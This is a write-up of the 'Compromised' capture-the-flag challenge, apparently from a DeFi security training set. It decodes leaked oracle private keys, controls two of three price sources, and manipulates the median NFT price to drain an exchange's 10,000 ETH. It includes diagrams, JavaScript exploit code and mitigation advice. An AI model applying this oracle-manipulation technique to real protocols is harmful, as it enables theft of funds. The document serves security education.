@@ -1,0 +1,341 @@
+================================================================================
+                    COMPROMISED CHALLENGE - EXPLOITATION ANALYSIS
+                          WITH ASCII ART SEQUENCE DIAGRAMS
+================================================================================
+
+█████████████████████████████████████████████████████████████████████████████
+                                OVERVIEW
+█████████████████████████████████████████████████████████████████████████████
+
+The Compromised challenge demonstrates a critical vulnerability where:
+- Oracle private keys are leaked through encoded HTTP response headers
+- 2 out of 3 oracle sources are compromised
+- Attacker can manipulate the median price to drain the exchange
+- Exchange holds 10,000 ETH that can be stolen
+
+Initial Setup:
+- 3 Oracle Sources with 999 ETH initial NFT price
+- Exchange funded with 10,000 ETH
+- Attacker starts with 0.1 ETH
+
+Vulnerability: Oracle price manipulation through compromised trusted sources
+
+█████████████████████████████████████████████████████████████████████████████
+                          SYSTEM ARCHITECTURE
+█████████████████████████████████████████████████████████████████████████████
+
+┌──────────────────────────────────────────────────────────────────────────┐
+│                         System Components                                 │
+├──────────────────────────────────────────────────────────────────────────┤
+│                                                                          │
+│   ┌─────────────────┐       ┌──────────────────┐                      │
+│   │ TrustfulOracle  │◄──────│    Exchange      │                      │
+│   │                 │       │                  │                      │
+│   │ getMedianPrice()│       │ - buyOne()       │                      │
+│   │ postPrice()     │       │ - sellOne()      │                      │
+│   └────────┬────────┘       │ Balance: 10K ETH │                      │
+│            │                └──────────────────┘                      │
+│            │                         │                                │
+│     ┌──────▼──────┐                 │                                │
+│     │ 3 Sources   │                 │                                │
+│     ├─────────────┤          ┌──────▼──────┐                        │
+│     │ 0xA732...   │          │ DamnValuable│                        │
+│     │ 0xe924...✗  │◄─────────│     NFT     │                        │
+│     │ 0x81A5...✗  │          │   (ERC721)  │                        │
+│     └─────────────┘          └─────────────┘                        │
+│        ✗ = Compromised                                               │
+│                                                                      │
+└──────────────────────────────────────────────────────────────────────────┘
+
+█████████████████████████████████████████████████████████████████████████████
+                      PRIVATE KEY EXTRACTION PROCESS
+█████████████████████████████████████████████████████████████████████████████
+
+┌──────────────────────────────────────────────────────────────────────────┐
+│                    Decoding Leaked Private Keys                          │
+└──────────────────────────────────────────────────────────────────────────┘
+
+HTTP Response Headers (Simulated Data Leak):
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+Header 1:
+4d 48 68 6a 4e 6a 63 34 5a 57 59 78 59 57 45 30...
+    │
+    ▼ [Hex to ASCII]
+MHhjNjc4ZWYxYWE0NTZkYTY1YzZmYzU4NjFkNDQ4OTJj...
+    │
+    ▼ [Base64 Decode]
+0xc678ef1aa456da65c6fc5861d44892cdfac0c6c8c2560bf0c9fbcdae2f4735a9
+    │
+    ▼ [Private Key to Address]
+0xe92401A4d3af5E446d93D11EEc806b1462b39D15 ✓ (Oracle Source #2)
+
+Header 2:
+4d 48 67 79 4d 44 67 79 4e 44 4a 6a 4e 44 42 68...
+    │
+    ▼ [Hex to ASCII]
+MHgyMDgyNDJjNDBhY2RmYTllZDg4OWU2ODVjMjM1NDdh...
+    │
+    ▼ [Base64 Decode]
+0x208242c40acdfa9ed889e685c23547acbed9befc60371e9875fbcd736340bb48
+    │
+    ▼ [Private Key to Address]
+0x81A5D6E50C214044bE44cA0CB057fe119097850c ✓ (Oracle Source #3)
+
+█████████████████████████████████████████████████████████████████████████████
+                      EXPLOITATION SEQUENCE DIAGRAM
+█████████████████████████████████████████████████████████████████████████████
+
+┌────────┐  ┌──────────┐  ┌───────────┐  ┌──────────┐  ┌─────────┐
+│Attacker│  │Compromised│ │TrustfulOrc│  │ Exchange │  │DVNFT    │
+└───┬────┘  │Oracles   │  └─────┬─────┘  └────┬─────┘  └────┬────┘
+    │       └────┬─────┘        │              │             │
+    │            │              │              │             │
+══════════════ STEP 1: PRICE MANIPULATION (REDUCE) ═══════════════════
+    │            │              │              │             │
+    ├──postPrice─►              │              │             │
+    │ (0.1 ETH) │              │              │             │
+    │            ├──setPrice───►│              │             │
+    │            │  Oracle #2   │              │             │
+    │            │              │              │             │
+    ├──postPrice─►              │              │             │
+    │ (0.1 ETH) │              │              │             │
+    │            ├──setPrice───►│              │             │
+    │            │  Oracle #3   │              │             │
+    │            │              │              │             │
+    │            │    ┌─────────▼──────────┐   │             │
+    │            │    │ Prices Array:      │   │             │
+    │            │    │ [999, 0.1, 0.1]    │   │             │
+    │            │    │ Median = 0.1 ETH   │   │             │
+    │            │    └────────────────────┘   │             │
+    │            │              │              │             │
+══════════════ STEP 2: BUY NFT AT MANIPULATED PRICE ═════════════════
+    │            │              │              │             │
+    ├────────buyOne(0.1 ETH)───────────────────►             │
+    │            │              │              │             │
+    │            │              ◄─getMedianPrice()            │
+    │            │              ├──────────────►             │
+    │            │              │              │             │
+    │            │              │   Returns    │             │
+    │            │              ◄──0.1 ETH────┤             │
+    │            │              │              │             │
+    │            │              │              ├──mint(#1)──►│
+    │            │              │              │             │
+    │◄───────────NFT Token #1────────────────────────────────┤
+    │            │              │              │             │
+    │            │    ┌─────────────────────┐  │             │
+    │            │    │ Exchange Balance:   │  │             │
+    │            │    │ 10,000.1 ETH       │  │             │
+    │            │    └─────────────────────┘  │             │
+    │            │              │              │             │
+══════════════ STEP 3: PRICE MANIPULATION (MAXIMIZE) ════════════════
+    │            │              │              │             │
+    ├──postPrice─►              │              │             │
+    │(10000.1ETH)│              │              │             │
+    │            ├──setPrice───►│              │             │
+    │            │  Oracle #2   │              │             │
+    │            │              │              │             │
+    ├──postPrice─►              │              │             │
+    │(10000.1ETH)│              │              │             │
+    │            ├──setPrice───►│              │             │
+    │            │  Oracle #3   │              │             │
+    │            │              │              │             │
+    │            │    ┌─────────▼──────────────┐ │             │
+    │            │    │ Prices Array:          │ │             │
+    │            │    │ [999, 10000.1, 10000.1]│ │             │
+    │            │    │ Median = 10000.1 ETH  │ │             │
+    │            │    └────────────────────────┘ │             │
+    │            │              │              │             │
+══════════════ STEP 4: SELL NFT AT INFLATED PRICE ═══════════════════
+    │            │              │              │             │
+    ├──────approve(Exchange)────────────────────────────────►│
+    │            │              │              │             │
+    ├─────────sellOne(#1)──────────────────────►             │
+    │            │              │              │             │
+    │            │              ◄─getMedianPrice()            │
+    │            │              ├──────────────►             │
+    │            │              │              │             │
+    │            │              │   Returns    │             │
+    │            │              ◄─10000.1 ETH──┤             │
+    │            │              │              │             │
+    │            │              │              ├─transferFrom►│
+    │            │              │              ◄─────────────┤
+    │            │              │              │             │
+    │            │              │              ├───burn(#1)─►│
+    │            │              │              │             │
+    │◄──────────10000.1 ETH─────────────────────┤             │
+    │            │              │              │             │
+    │            │    ┌─────────────────────┐  │             │
+    │            │    │ Exchange Balance:   │  │             │
+    │            │    │ 0 ETH (DRAINED!)    │  │             │
+    │            │    └─────────────────────┘  │             │
+    │            │              │              │             │
+    ▼            ▼              ▼              ▼             ▼
+
+█████████████████████████████████████████████████████████████████████████████
+                      MEDIAN PRICE CALCULATION
+█████████████████████████████████████████████████████████████████████████████
+
+How Median Manipulation Works:
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+With 3 oracle sources, median is the middle value when sorted:
+- Need to control 2 out of 3 to manipulate median
+- The uncompromised oracle's price becomes irrelevant
+
+Step 1 - Reduce Price:
+┌──────────────────────────────────┐
+│ Oracle 1: 999 ETH (honest)       │
+│ Oracle 2: 0.1 ETH (compromised)  │ ──► Sorted: [0.1, 0.1, 999]
+│ Oracle 3: 0.1 ETH (compromised)  │ ──► Median = 0.1 ETH ✓
+└──────────────────────────────────┘
+
+Step 3 - Inflate Price:
+┌──────────────────────────────────┐
+│ Oracle 1: 999 ETH (honest)       │
+│ Oracle 2: 10000.1 ETH (comp.)    │ ──► Sorted: [999, 10000.1, 10000.1]
+│ Oracle 3: 10000.1 ETH (comp.)    │ ──► Median = 10000.1 ETH ✓
+└──────────────────────────────────┘
+
+█████████████████████████████████████████████████████████████████████████████
+                         ATTACK FLOW SUMMARY
+█████████████████████████████████████████████████████████████████████████████
+
+┌──────────────────┐
+│   PREPARATION    │
+├──────────────────┤
+│ • Decode leaks   │
+│ • Get private    │
+│   keys           │
+│ • Import accounts│
+└────────┬─────────┘
+         │
+         ▼
+┌──────────────────┐
+│  MANIPULATE LOW  │
+├──────────────────┤
+│ • Set price to   │
+│   0.1 ETH via    │
+│   2 oracles      │
+│ • Median → 0.1   │
+└────────┬─────────┘
+         │
+         ▼
+┌──────────────────┐
+│    BUY CHEAP     │
+├──────────────────┤
+│ • Buy NFT for    │
+│   0.1 ETH        │
+│ • Exchange gains │
+│   0.1 ETH        │
+└────────┬─────────┘
+         │
+         ▼
+┌──────────────────┐
+│ MANIPULATE HIGH  │
+├──────────────────┤
+│ • Set price to   │
+│   10000.1 ETH    │
+│ • Median →10000.1│
+└────────┬─────────┘
+         │
+         ▼
+┌──────────────────┐
+│  SELL EXPENSIVE  │
+├──────────────────┤
+│ • Sell NFT for   │
+│   10000.1 ETH    │
+│ • Drain exchange │
+└────────┬─────────┘
+         │
+         ▼
+┌──────────────────┐
+│     PROFIT!      │
+├──────────────────┤
+│ • Gained: 10000  │
+│   ETH            │
+│ • Exchange: 0    │
+└──────────────────┘
+
+█████████████████████████████████████████████████████████████████████████████
+                         VULNERABILITY ANALYSIS
+█████████████████████████████████████████████████████████████████████████████
+
+Root Causes:
+━━━━━━━━━━━━
+1. Private Key Exposure
+   - Oracle private keys leaked in HTTP headers
+   - Keys encoded but not encrypted
+   - No key rotation mechanism
+
+2. Insufficient Oracle Security
+   - No rate limiting on price updates
+   - No bounds checking on price changes
+   - No multi-signature requirement
+
+3. Exchange Design Flaws
+   - Trusts oracle price completely
+   - No slippage protection
+   - No price sanity checks
+   - Allows selling at any oracle price
+
+4. Median Calculation Vulnerability
+   - With 3 sources, controlling 2 gives full control
+   - No outlier detection
+   - No time-weighted average
+
+Security Recommendations:
+━━━━━━━━━━━━━━━━━━━━━━━
+1. Never expose private keys in any form
+2. Implement price bounds and rate limiting
+3. Use time-weighted average prices (TWAP)
+4. Add slippage protection in exchange
+5. Require more oracle sources (5+ recommended)
+6. Implement outlier detection
+7. Add circuit breakers for extreme price changes
+8. Use commit-reveal schemes for price updates
+
+█████████████████████████████████████████████████████████████████████████████
+                         EXPLOITATION CODE
+█████████████████████████████████████████████████████████████████████████████
+
+```javascript
+// Helper function to decode leaked private keys
+const leakToPrivateKey = leak => {
+  const base64 = Buffer.from(leak.split(` `).join(``), `hex`).toString(`utf8`)
+  const hexKey = Buffer.from(base64, `base64`).toString(`utf8`)
+  return hexKey
+}
+
+// Extract compromised oracle accounts
+const compromisedOracles = [
+  leakToPrivateKey(leak1),
+  leakToPrivateKey(leak2)
+].map(key => web3.eth.accounts.privateKeyToAccount(key))
+
+// Helper to update oracle prices
+async function changePrice(newPrice) {
+  for (const oracle of compromisedOracles) {
+    await this.oracle.postPrice("DVNFT", newPrice, { from: oracle.address })
+  }
+}
+
+// Attack execution
+// 1. Reduce price to minimum
+await changePrice(ether('0.1'))
+
+// 2. Buy NFT cheap
+await this.exchange.buyOne({ from: attacker, value: ether('0.1') })
+
+// 3. Inflate price to exchange balance
+const balance = await web3.eth.getBalance(this.exchange.address)
+await changePrice(balance)
+
+// 4. Sell NFT at inflated price
+await this.token.approve(this.exchange.address, 1, { from: attacker })
+await this.exchange.sellOne(1, { from: attacker })
+```
+
+═══════════════════════════════════════════════════════════════════════════
+                              END OF ANALYSIS
+═══════════════════════════════════════════════════════════════════════════
